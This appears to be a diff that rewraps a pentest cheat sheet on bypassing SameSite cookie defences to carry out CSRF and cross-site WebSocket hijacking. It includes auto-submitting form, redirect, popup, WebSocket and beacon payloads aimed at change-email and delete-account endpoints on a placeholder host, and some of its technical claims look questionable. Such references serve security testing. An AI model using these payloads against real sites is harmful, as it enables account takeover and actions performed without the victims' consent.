@@ -12,9 +12,11 @@
 
 ### 1. Lax+POST 2-Minute Window (Chrome)
 
-Chrome exception: cookies set w/o explicit `SameSite` (defaulting Lax) — cross-site top-level POST includes cookie for **2 minutes** after set.
+Chrome exception: cookies set w/o explicit `SameSite` (defaulting Lax) —
+cross-site top-level POST includes cookie for **2 minutes** after set.
 
-**Conditions:** no explicit `SameSite`; cookie set < 2 min ago; top-level navigation (form submit, not fetch/XHR).
+**Conditions:** no explicit `SameSite`; cookie set < 2 min ago; top-level
+navigation (form submit, not fetch/XHR).
 
 ```html
 <form method="POST" action="https://target.example.com/api/change-email">
@@ -23,11 +25,13 @@ Chrome exception: cookies set w/o explicit `SameSite` (defaulting Lax) — cross
 <script>document.forms[0].submit();</script>
 ```
 
-Trigger fresh cookie: force re-auth via cookie jar overflow or session expiry, deliver CSRF within 2-min window.
+Trigger fresh cookie: force re-auth via cookie jar overflow or session expiry,
+deliver CSRF within 2-min window.
 
 ### 2. Method Override — POST to GET Conversion
 
-Frameworks support HTTP method override → GET treated as POST server-side. Lax allows cross-site top-level GET w/ cookies.
+Frameworks support HTTP method override → GET treated as POST server-side. Lax
+allows cross-site top-level GET w/ cookies.
 
 ```sql
 _method=POST (Rails, Laravel, Flask)
@@ -42,7 +46,8 @@ X-HTTP-Method-Override: POST (header)
 
 ### 3. Redirect-Based Bypass
 
-Cross-site 302/303 redirect to target — redirected GET = top-level navigation, includes Lax cookies.
+Cross-site 302/303 redirect to target — redirected GET = top-level navigation,
+includes Lax cookies.
 
 ```html
 <script>window.location = 'https://target.example.com/redirect?url=/api/delete-account?confirm=true';</script>
@@ -50,7 +55,8 @@ Cross-site 302/303 redirect to target — redirected GET = top-level navigation,
 
 ### 4. Popup window.open()
 
-Top-level `window.open()` sends Lax cookies. For Strict: initial popup omits cookies; subsequent in-popup navigations are same-site and include them.
+Top-level `window.open()` sends Lax cookies. For Strict: initial popup omits
+cookies; subsequent in-popup navigations are same-site and include them.
 
 ```javascript
 window.open('https://target.example.com/api/action?param=value');
@@ -58,7 +64,8 @@ window.open('https://target.example.com/api/action?param=value');
 
 ### 5. WebSocket SameSite Handling
 
-WebSocket upgrade treated as GET → Lax cookies sent w/ cross-site WS handshakes. CSWSH possible even w/ Lax.
+WebSocket upgrade treated as GET → Lax cookies sent w/ cross-site WS handshakes.
+CSWSH possible even w/ Lax.
 
 ```javascript
 let ws = new WebSocket('wss://target.example.com/ws');
@@ -69,7 +76,8 @@ ws.onmessage = function(e) {
 
 ### 6. navigator.sendBeacon + fetch keepalive
 
-POST but not top-level navigation → Lax cookies **not** included. Only SameSite=None cookies sent.
+POST but not top-level navigation → Lax cookies **not** included. Only
+SameSite=None cookies sent.
 
 ```javascript
 navigator.sendBeacon('https://target.example.com/api/track', JSON.stringify({data: 'exfiltrated'}));
@@ -92,7 +100,8 @@ navigator.sendBeacon('https://target.example.com/api/track', JSON.stringify({dat
 ## Testing Checklist
 
 1. Check `SameSite` on all session + CSRF cookies — explicit vs. browser default
-2. Method override: `GET /endpoint?_method=POST&param=value` — server treat as POST?
+2. Method override: `GET /endpoint?_method=POST&param=value` — server treat as
+   POST?
 3. Lax+POST window: force fresh session, immediately attempt cross-site POST
 4. Redirect chains: find open redirects, chain w/ state-changing GET endpoints
 5. WebSocket: cross-site WS connection, verify cookies in upgrade
@@ -100,7 +109,10 @@ navigator.sendBeacon('https://target.example.com/api/track', JSON.stringify({dat
 
 ## Key Takeaways
 
-- Lax+POST 2-min window only for **default**-Lax cookies — explicitly setting `SameSite=Lax` closes this in Chrome
-- Method override (`_method`, `X-HTTP-Method-Override`) = most reliable Lax bypass
+- Lax+POST 2-min window only for **default**-Lax cookies — explicitly setting
+  `SameSite=Lax` closes this in Chrome
+- Method override (`_method`, `X-HTTP-Method-Override`) = most reliable Lax
+  bypass
 - WebSocket upgrades bypass Lax — treated as top-level GET
-- Strict harder but not impossible — popup two-step flows + same-site subdomains viable
+- Strict harder but not impossible — popup two-step flows + same-site subdomains
+  viable
